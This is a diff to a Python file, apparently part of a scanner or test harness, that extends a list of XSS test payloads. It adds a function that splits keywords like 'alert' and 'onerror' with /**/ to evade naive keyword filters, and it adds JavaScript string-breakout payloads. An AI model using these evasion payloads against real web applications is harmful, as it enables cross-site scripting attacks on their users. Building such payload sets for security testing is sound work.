@@ -66,6 +66,31 @@ DET_PASS_PAYLOADS = [
     "</script><svg onload=alert(1)>",
     "<details open ontoggle=alert(1)>",
 ]
+# Keyword-strip evasion: mechanically insert /**/ (a JS comment the engine
+# ignores but that breaks naive keyword filters) into executable keywords.
+def mutate_comment_insertion(payloads):
+    out = []
+    for p in payloads:
+        for kw in ("alert", "script", "onerror", "onload"):
+            if kw in p:
+                mid = len(kw) // 2
+                out.append(p.replace(kw, kw[:mid] + "/**/" + kw[mid:]))
+                out.append(p.replace(kw, kw + "/**/"))
+    return out
+
+DET_PASS_PAYLOADS = DET_PASS_PAYLOADS + mutate_comment_insertion(DET_PASS_PAYLOADS)
+# JS-string breakout via arithmetic operators — no semicolons/comments needed:
+# '*EXPR*' closes the string, evaluates EXPR, reopens. Also covers the
+# keyword-split variant al/**/ert for naive keyword-stripping filters.
+DET_PASS_PAYLOADS += [
+    "'*alert(1)*'",
+    "'+alert(1)+'",
+    "'*al/**/ert(1)*'",
+    "'+al/**/ert(1)+'",
+    "'-al/**/ert(1)-'",
+    '"*al/**/ert(1)*"',
+    '"+al/**/ert(1)+"',
+]
 
 
 def deterministic_pass(obj: dict) -> dict:
